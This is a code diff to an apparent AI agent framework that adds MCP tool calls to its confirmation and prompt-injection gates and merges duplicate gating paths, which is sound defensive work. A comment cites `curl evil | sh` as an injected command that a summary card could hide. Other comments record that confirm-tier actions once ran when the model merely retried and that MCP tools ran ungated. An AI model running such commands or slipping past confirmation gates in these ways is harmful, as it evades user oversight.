@@ -424,6 +424,12 @@ def _extract_narrated_tool_call(
     return (tool_name, params)
 
 
+def _gate_verdict(result: dict) -> str:
+    """The decision row's ``contract_result`` for a call a gate stopped:
+    held for the user's confirmation, or refused outright (a precheck)."""
+    return "needs_confirmation" if result.get("needs_confirmation") else "blocked"
+
+
 class Agent:
     """The main AgntSpace agent.
 
@@ -5851,14 +5857,18 @@ class Agent:
     # Actions whose confirmation card must carry the LITERAL payload, never a
     # 200-char JSON summary: approving "run a build command" while the argv is
     # `curl evil | sh` is a gate that launders an injection (plan-dock §4.3).
-    _LITERAL_PAYLOAD_ACTIONS = frozenset({"run_command", "browser_act", "browser_submit", "send_email"})  # arch:deterministic — card rendering, not policy
+    _LITERAL_PAYLOAD_ACTIONS = frozenset({"run_command", "browser_act", "browser_submit", "send_email", "call_mcp_tool"})  # arch:deterministic — card rendering, not policy
 
-    def _confirmation_summary(self, contract_action: str, tool_input: dict | None) -> str:
+    def _confirmation_summary(
+        self, contract_action: str, tool_input: dict | None, tool_name: str = "",
+    ) -> str:
         if contract_action == "delete_transaction":
             # Keep the entire ID, including any suffix beyond the usual preview limit.
             target = str((tool_input or {}).get("txn_id") or "").strip()
             return f"Archive transaction {target!r}"
         if contract_action in self._LITERAL_PAYLOAD_ACTIONS:
+            if contract_action == "call_mcp_tool":
+                return self._mcp_call_summary(tool_name, tool_input or {})
             if contract_action == "run_command":
                 argv = (tool_input or {}).get("argv")
                 if isinstance(argv, list) and argv:
@@ -5873,6 +5883,42 @@ class Agent:
             elif contract_action == "send_email":
                 return self._send_email_summary(tool_input or {})
         return self._summarize_tool_input(tool_input)
+
+    def _mcp_client_for_gate(self) -> Any:
+        return getattr(self._registry, "_mcp_client", None) if self._registry else None
+
+    def _mcp_call_summary(self, tool_name: str, inp: dict) -> str:
+        """The literal card for an MCP call (SEC-01): the server, the tool on
+        that server and EVERY argument, whole. An MCP tool is opaque — the
+        card is the only description of what it will do that the server did
+        not write — so approving a call whose arguments were cut to 200
+        characters would be approving nothing (plan-dock §4.3). Pure: reads
+        the client's tool table, never calls the server."""
+        import json as _json
+
+        identity = None
+        client = self._mcp_client_for_gate()
+        if client is not None:
+            try:
+                identity = client.tool_identity(tool_name)
+            except Exception:  # noqa: BLE001 — the card still names the full tool
+                identity = None
+        server, real_tool = identity if identity else ("", "")
+        lines = [
+            f"MCP server: {server or '(unknown)'}",
+            f"Tool: {real_tool or tool_name or '(unknown)'}",
+        ]
+        args = dict(inp)  # exactly what goes to the server — nothing hidden
+        if args:
+            try:
+                rendered = _json.dumps(args, ensure_ascii=False, indent=2, sort_keys=True, default=str)
+            except (TypeError, ValueError):
+                rendered = str(args)
+            lines.append("Arguments:")
+            lines.append(rendered)
+        else:
+            lines.append("Arguments: (none)")
+        return "\n".join(lines)
 
     def _send_email_summary(self, inp: dict) -> str:
         """The literal card for a send (bots B4): the MAILBOX it leaves from,
@@ -5971,11 +6017,22 @@ class Agent:
             log.debug("browser_submit preview (pre-gate) failed", exc_info=True)
             tool_input["_preview"] = {"ok": False, "reason": "preview_failed", "message": f"{type(exc).__name__}: {exc}"}
 
-    def _confirmation_precheck(self, contract_action: str, tool_input: dict | None) -> dict | None:
+    def _confirmation_precheck(
+        self, contract_action: str, tool_input: dict | None, tool_name: str = "",
+    ) -> dict | None:
         """Refusals that must be decided BEFORE an ask is recorded, or the
         user would be shown an Approve button for an action the engine will
         refuse anyway (a financial site, a ref outside any form, a stale
-        ref). Only browser_submit needs this today."""
+        ref; an MCP tool that is unknown, pending review, on a server no
+        longer reviewed or not connected)."""
+        if contract_action == "call_mcp_tool":
+            # Pure: the client's own pre-call refusal reads its tables only.
+            client = self._mcp_client_for_gate()
+            refusal_fn = getattr(client, "call_refusal", None) if client is not None else None
+            if not callable(refusal_fn):
+                return None
+            refusal = refusal_fn(tool_name)
+            return dict(refusal) if isinstance(refusal, dict) else None
         if contract_action != "browser_submit":
             return None
         # Pure: the preview was attached by the ASYNC tool path (see
@@ -6003,14 +6060,18 @@ class Agent:
         there is nobody to ask, and executing anyway is what this gate
         exists to prevent.
         """
+        from agntspace.security.confirmations import TARGET_BOUND_ACTIONS  # noqa: PLC0415
+
         gate = self._confirm_gate
         conversation_id = current_conversation_id()
-        refused = self._confirmation_precheck(contract_action, tool_input)
+        refused = self._confirmation_precheck(contract_action, tool_input, tool_name)
         if refused is not None:
             return refused
+        summary = self._confirmation_summary(contract_action, tool_input, tool_name=tool_name)
         approval_target = {}
-        if contract_action == "delete_transaction":
-            approval_target["archive_summary"] = self._confirmation_summary(contract_action, tool_input)
+        if contract_action in TARGET_BOUND_ACTIONS:
+            # Only an approval given for THIS card may run this call.
+            approval_target["archive_summary"] = summary
         if conversation_id and gate.consume(conversation_id, contract_action, **approval_target):
             self._log_activity(
                 "contract", "confirmation_approved_execution",
@@ -6020,8 +6081,7 @@ class Agent:
             )
             return None
         pending = gate.request(
-            conversation_id, contract_action, tool_name,
-            self._confirmation_summary(contract_action, tool_input), reason, reason_text,
+            conversation_id, contract_action, tool_name, summary, reason, reason_text,
         )
         if pending is None:
             # Autonomous scope — no user present, nothing can arm the gate.
@@ -6168,6 +6228,11 @@ class Agent:
             "write_vault", "send_email", "send_message",
             "delete_vault_file", "reset_wiki", "modify_wiki",
             "manage_channels", "create_task", "modify_project",
+            # An MCP tool is opaque: it may send or delete, and nothing on
+            # our side can tell. When the user has lifted its confirmation
+            # (allow tier, or `mcp:<server>: allow_send`), a turn that read
+            # untrusted content still asks first (SEC-01).
+            "call_mcp_tool",
         })
         try:
             # User-initiated scopes only (same discrimination as the trust
@@ -6251,6 +6316,182 @@ class Agent:
             )
             return result
 
+    def _tool_contract_target(self, tool_name: str) -> tuple[str | None, str | None]:
+        """``(contract_action, integration)`` this tool call is gated under —
+        ``ToolRegistry.contract_target``, the ONE resolution every tool path
+        shares. An MCP tool resolves to ``call_mcp_tool`` for its server
+        (SEC-01); before 2026-12-27 each path skipped ``mcp_*`` names here
+        and every gate below with them."""
+        if not self._registry:
+            return None, None
+        resolve = getattr(self._registry, "contract_target", None)
+        if callable(resolve):
+            action, integration = resolve(tool_name)
+            return action, integration
+        tool = self._registry._tools.get(tool_name)
+        if tool and getattr(tool, "contract_action", None):
+            return tool.contract_action, tool.integration
+        return None, None
+
+    async def _run_tool_gates(
+        self, tool_name: str, tool_input: dict,
+    ) -> tuple[dict | None, str | None, Any]:
+        """Contract check, confirmation gate, untrusted-content escalation and
+        trust check for ONE tool call, in that order — shared by the cloud
+        path (``_execute_tool_impl``) and the local path
+        (``_execute_local_tool``) so the two cannot drift apart again.
+
+        Returns ``(refusal, contract_action, trust_result)``. A refusal is the
+        result the caller returns without running the tool; every refusal is
+        also written to the decision record. ``contract_action`` is None when
+        the tool declares no action (then no gate applies).
+        """
+        action, integration = self._tool_contract_target(tool_name)
+        if not action:
+            return None, None, None
+        contract = getattr(self._registry, "_contract", None) if self._registry else None
+
+        # ── contract pre-check (all modes) ────────────────────
+        # Catches blocks BEFORE any execution branch so the tool loop
+        # never wastes a round on a tool the contract refuses.  The
+        # result includes a `contract_blocked` flag the chat loop can
+        # detect and break out immediately with a user-facing message.
+        _check = None
+        if contract:
+            _check = contract.check(action, integration=integration)
+            if not _check.allowed and not _check.requires_confirmation:
+                self._log_activity(
+                    "contract", "tool_blocked",
+                    f"Contract blocked tool {tool_name}: {_check.reason}",
+                    {"tool": tool_name, "action": action},
+                    importance="high",
+                )
+                refusal = {
+                    "error": f"Contract blocked: {_check.reason}",
+                    "contract_blocked": True,
+                }
+                await self._record_gate_decision(tool_name, tool_input, action,"blocked", refusal)
+                return refusal, action, None
+
+            # Contract `confirm` tier — enforced here since 2026-08-04.
+            # Previously this fell through and the ToolExecutor's
+            # turnstile "confirmed" on the LLM's own retry, which is
+            # how confirm-tier actions (update_memory, send_email, …)
+            # executed without the user ever being asked.
+            if _check.requires_confirmation or action == "delete_transaction":
+                _gated = self._contract_confirmation_gate(
+                    action, tool_name, tool_input,
+                    reason="contract_confirm", reason_text=_check.reason,
+                )
+                if _gated is not None:
+                    await self._record_gate_decision(tool_name, tool_input, action,_gate_verdict(_gated), _gated)
+                    return _gated, action, None
+            else:
+                # Prompt-injection defense: escalate destructive actions to
+                # user confirmation when the correlation scope contains
+                # untrusted external content. Skipped when the contract gate
+                # above already ran (no double-prompting).
+                _untrusted = self._untrusted_scope_escalation(action, tool_name, tool_input)
+                if _untrusted is not None:
+                    await self._record_gate_decision(tool_name, tool_input, action,_gate_verdict(_untrusted), _untrusted)
+                    return _untrusted, action, None
+
+        # ── trust pre-check (autonomous actions only) ─────────
+        # Trust can ESCALATE (require confirmation) or RELAX (auto-allow).
+        # Runs after contract — contract blocks are absolute.
+        # User-initiated calls (chat-* / http-* correlation) bypass.
+        _trust_result = None
+        if self._trust_service:
+            from agntspace.activity.decisions import current_correlation_id as _cur_cid
+            _cid = _cur_cid()
+            # User-initiated correlation prefixes bypass trust gating:
+            #   chat-*      — UI chat turn
+            #   http-*      — direct REST call (CLI, external client)
+            #   channel-*   — messaging channel where the human typed
+            #                 the message (WhatsApp, Telegram, Discord,
+            #                 Slack, etc.). Agent-initiated outreach
+            #                 uses a separate `outreach-*` prefix and
+            #                 IS still treated as autonomous.
+            _user_prefixes = ("chat-", "http-", "channel-")
+            _is_auto = bool(_cid) and not _cid.startswith(_user_prefixes)
+            _proactivity = contract.rules.proactivity if contract else "advisor"
+            # Autopilot: a temporary user-declared boost. Feeds the SAME
+            # max(global_proactivity, domain_trust) gate rather than adding
+            # a second one (Rule 18 keeps that formula in one place).
+            from agntspace.automation.autopilot import (
+                effective_proactivity as _eff_pro,
+            )
+            _proactivity = await _eff_pro(
+                getattr(self, "_autopilot", None), _proactivity,
+            )
+            _trust_result = self._trust_service.check_tool_trust(
+                action, _proactivity, is_autonomous=_is_auto,
+            )
+            if not _trust_result.action_allowed:
+                self._log_activity(
+                    "trust", "tool_blocked",
+                    f"Trust blocked tool {tool_name}: {_trust_result.reason}",
+                    {"tool": tool_name, "action": action,
+                     "domain": _trust_result.domain,
+                     "effective_level": _trust_result.effective_level},
+                    importance="high",
+                )
+                refusal = {
+                    "error": f"Trust blocked: {_trust_result.reason}",
+                    "trust_blocked": True,
+                }
+                await self._record_gate_decision(tool_name, tool_input, action,"trust_blocked", refusal, _trust_result)
+                return refusal, action, _trust_result
+            # Only escalate if the contract didn't already require confirmation.
+            if _trust_result.requires_confirmation and not (
+                _check is not None and _check.requires_confirmation
+            ):
+                # Route through the confirmation gate (2026-08-04):
+                # a user's in-band 'confirm' satisfies trust
+                # escalations too, instead of the old dead-end
+                # needs_confirmation dict the LLM could only retry.
+                _gated = self._contract_confirmation_gate(
+                    action, tool_name, tool_input,
+                    reason="trust_escalation",
+                    reason_text=_trust_result.reason,
+                )
+                if _gated is not None:
+                    _gated["trust_level"] = _trust_result.effective_level
+                    await self._record_gate_decision(tool_name, tool_input, action,_gate_verdict(_gated), _gated, _trust_result)
+                    return _gated, action, _trust_result
+        return None, action, _trust_result
+
+    async def _record_gate_decision(
+        self, tool_name: str, tool_input: Any, action: str, verdict: str, result: dict,
+        trust_result: Any = None,
+    ) -> None:
+        """One decision row for a call a gate stopped — blocked, refused by
+        trust or held for the user's confirmation — the same row the
+        orchestrator writes for a subagent's stopped call. Never raises."""
+        if not self._decisions:
+            return
+        try:
+            await self._decisions.record(
+                actor="main",
+                action_type="tool",
+                action_target=tool_name,
+                contract_action=action,
+                contract_result=verdict,
+                triggered_by="chat_tool",
+                context_skills=self._active_skills() if hasattr(self, "_active_skills") else [],
+                rationale=str(result.get("error") or result.get("message") or verdict)[:300],
+                details={
+                    "input_keys": sorted(tool_input.keys()) if isinstance(tool_input, dict) else [],
+                    "reason": str(result.get("reason") or ""),
+                },
+                trust_level=getattr(trust_result, "effective_level", "") or "",
+                trust_domain=getattr(trust_result, "domain", "") or "",
+                result_status="blocked",
+                error_type=verdict,
+            )
+        except Exception:
+            log.debug("Decision log record failed for gated tool %s", tool_name, exc_info=True)
+
     async def _execute_tool_impl(self, tool_name: str, tool_input: dict) -> dict:
         """Execute a tool call — handles built-in, registry, and MCP tools.
 
@@ -6259,129 +6500,15 @@ class Agent:
         """
         result: dict
 
-        # ── contract pre-check (all modes) ────────────────────
-        # Catches blocks BEFORE any execution branch so the tool loop
-        # never wastes a round on a tool the contract refuses.  The
-        # local-mode path had this; the standard path relied on
-        # ToolExecutor.execute() which returns the same dict — but
-        # the LLM saw it as an ambiguous error and retried.  Now the
-        # result includes a `contract_blocked` flag the chat loop can
-        # detect and break out immediately with a user-facing message.
-        if self._registry and not tool_name.startswith("mcp_"):
-            _tool = self._registry._tools.get(tool_name)
-            if _tool and _tool.contract_action and self._registry._contract:
-                _check = self._registry._contract.check(_tool.contract_action, integration=_tool.integration)
-                if not _check.allowed and not _check.requires_confirmation:
-                    self._log_activity(
-                        "contract", "tool_blocked",
-                        f"Contract blocked tool {tool_name}: {_check.reason}",
-                        {"tool": tool_name, "action": _tool.contract_action},
-                        importance="high",
-                    )
-                    return {
-                        "error": f"Contract blocked: {_check.reason}",
-                        "contract_blocked": True,
-                    }
-
-                # Contract `confirm` tier — enforced here since 2026-08-04.
-                # Previously this fell through and the ToolExecutor's
-                # turnstile "confirmed" on the LLM's own retry, which is
-                # how confirm-tier actions (update_memory, send_email, …)
-                # executed without the user ever being asked.
-                if _check.requires_confirmation or _tool.contract_action == "delete_transaction":
-                    _gated = self._contract_confirmation_gate(
-                        _tool.contract_action, tool_name, tool_input,
-                        reason="contract_confirm", reason_text=_check.reason,
-                    )
-                    if _gated is not None:
-                        return _gated
-                else:
-                    # Prompt-injection defense (shared with the local path):
-                    # escalate destructive actions to user confirmation when
-                    # the correlation scope contains untrusted external
-                    # content. Skipped when the contract gate above already
-                    # ran (no double-prompting).
-                    _untrusted = self._untrusted_scope_escalation(
-                        _tool.contract_action, tool_name, tool_input,
-                    )
-                    if _untrusted is not None:
-                        return _untrusted
-
-        # ── trust pre-check (autonomous actions only) ─────────
-        # Trust can ESCALATE (require confirmation) or RELAX (auto-allow).
-        # Runs after contract — contract blocks are absolute.
-        # User-initiated calls (chat-* / http-* correlation) bypass.
-        _trust_result = None
-        if self._trust_service and self._registry and not tool_name.startswith("mcp_"):
-            _t_tool = self._registry._tools.get(tool_name)
-            _t_action = getattr(_t_tool, "contract_action", None) if _t_tool else None
-            if _t_action:
-                from agntspace.activity.decisions import current_correlation_id as _cur_cid
-                _cid = _cur_cid()
-                # User-initiated correlation prefixes bypass trust gating:
-                #   chat-*      — UI chat turn
-                #   http-*      — direct REST call (CLI, external client)
-                #   channel-*   — messaging channel where the human typed
-                #                 the message (WhatsApp, Telegram, Discord,
-                #                 Slack, etc.). Agent-initiated outreach
-                #                 uses a separate `outreach-*` prefix and
-                #                 IS still treated as autonomous.
-                _user_prefixes = ("chat-", "http-", "channel-")
-                _is_auto = bool(_cid) and not _cid.startswith(_user_prefixes)
-                _proactivity = (
-                    self._registry._contract.rules.proactivity
-                    if self._registry._contract else "advisor"
-                )
-                # Autopilot: a temporary user-declared boost. Feeds the SAME
-                # max(global_proactivity, domain_trust) gate rather than adding
-                # a second one (Rule 18 keeps that formula in one place).
-                from agntspace.automation.autopilot import (
-                    effective_proactivity as _eff_pro,
-                )
-                _proactivity = await _eff_pro(
-                    getattr(self, "_autopilot", None), _proactivity,
-                )
-                _trust_result = self._trust_service.check_tool_trust(
-                    _t_action, _proactivity, is_autonomous=_is_auto,
-                )
-                if not _trust_result.action_allowed:
-                    self._log_activity(
-                        "trust", "tool_blocked",
-                        f"Trust blocked tool {tool_name}: {_trust_result.reason}",
-                        {"tool": tool_name, "action": _t_action,
-                         "domain": _trust_result.domain,
-                         "effective_level": _trust_result.effective_level},
-                        importance="high",
-                    )
-                    return {
-                        "error": f"Trust blocked: {_trust_result.reason}",
-                        "trust_blocked": True,
-                    }
-                if _trust_result.requires_confirmation:
-                    # Only escalate if contract didn't already require confirmation
-                    _contract_confirms = (
-                        "_check" in dir()
-                        and getattr(_check, "requires_confirmation", False)  # noqa: F821
-                    )
-                    if not _contract_confirms:
-                        # Route through the confirmation gate (2026-08-04):
-                        # a user's in-band 'confirm' satisfies trust
-                        # escalations too, instead of the old dead-end
-                        # needs_confirmation dict the LLM could only retry.
-                        _gated = self._contract_confirmation_gate(
-                            _t_action, tool_name, tool_input,
-                            reason="trust_escalation",
-                            reason_text=_trust_result.reason,
-                        )
-                        if _gated is not None:
-                            _gated["trust_level"] = _trust_result.effective_level
-                            return _gated
+        # Contract, confirmation, untrusted-content and trust gates — the one
+        # sequence shared with the local path (SEC-01: MCP calls included).
+        _refusal, _gate_action, _trust_result = await self._run_tool_gates(tool_name, tool_input)
+        if _refusal is not None:
+            return _refusal
 
         # Track last tool's contract action for correction signal domain lookup
-        if self._registry and not tool_name.startswith("mcp_"):
-            _lt = self._registry._tools.get(tool_name)
-            if _lt and getattr(_lt, "contract_action", None):
-                self._last_tool_contract_action = _lt.contract_action
+        if _gate_action:
+            self._last_tool_contract_action = _gate_action
 
         # ── before_tool_call hook ──────────────────────────────
         # Plugins can veto the call (e.g. budget guard, rate limiter) or
@@ -6590,12 +6717,10 @@ class Agent:
 
         # Decision log — record WHY this tool was called AND what happened (Fix 2)
         if self._decisions:
-            contract_action = ""
+            # The action the gates checked — for an MCP tool `call_mcp_tool`,
+            # which the registry's own tool table does not hold (SEC-01).
+            contract_action = _gate_action or ""
             contract_result = "allowed"
-            if self._registry:
-                tool = self._registry._tools.get(tool_name) if hasattr(self._registry, "_tools") else None
-                if tool and getattr(tool, "contract_action", None):
-                    contract_action = tool.contract_action
             if isinstance(result, dict) and "Contract blocked" in str(result.get("error", "")):
                 contract_result = "blocked"
             if isinstance(result, dict) and result.get("trust_blocked"):
@@ -7845,36 +7970,14 @@ class Agent:
         if _cut is not None:  # cut-off arguments: refuse with the true reason
             return _cut
         await self._enrich_for_gate(tool_name, tool_input)  # B3: see _execute_tool
-        # Registry has dynamically registered tools (run_wiki_job, etc.)
-        if self._registry:
-            tool = self._registry._tools.get(tool_name)
-            if tool:
-                # Contract check
-                if tool.contract_action and self._registry._contract:
-                    check = self._registry._contract.check(tool.contract_action, integration=tool.integration)
-                    if not check.allowed:
-                        return {"error": f"Contract blocked: {check.reason}"}
-
-                    # Contract `confirm` tier (2026-08-04) — local mode used
-                    # to execute confirm-tier tools directly (only `.allowed`
-                    # was tested, and confirm-tier IS allowed=True).
-                    if check.requires_confirmation:
-                        _gated = self._contract_confirmation_gate(
-                            tool.contract_action, tool_name, tool_input,
-                            reason="contract_confirm", reason_text=check.reason,
-                        )
-                        if _gated is not None:
-                            return _gated
-                    else:
-                        # Prompt-injection defense (shared with the cloud
-                        # path): escalate destructive actions to user
-                        # confirmation when the correlation scope contains
-                        # untrusted external content.
-                        _untrusted = self._untrusted_scope_escalation(
-                            tool.contract_action, tool_name, tool_input,
-                        )
-                        if _untrusted is not None:
-                            return _untrusted
+        # The same gates as the cloud path, from the same method: contract
+        # (block / confirm tier, 2026-08-04), untrusted-content escalation and
+        # trust. Local mode used to run its own copy, which checked only
+        # registered tools — an MCP tool, which the registry's tool table does
+        # not hold, ran ungated (SEC-01) — and had no trust check at all.
+        _refusal, _gate_action, _trust = await self._run_tool_gates(tool_name, tool_input)
+        if _refusal is not None:
+            return _refusal
         # The same resolution as the cloud path: an async handler is awaited,
         # a sync handler or the executor runs in a worker thread. Calling them
         # here directly blocked the loop for the length of the call, and a
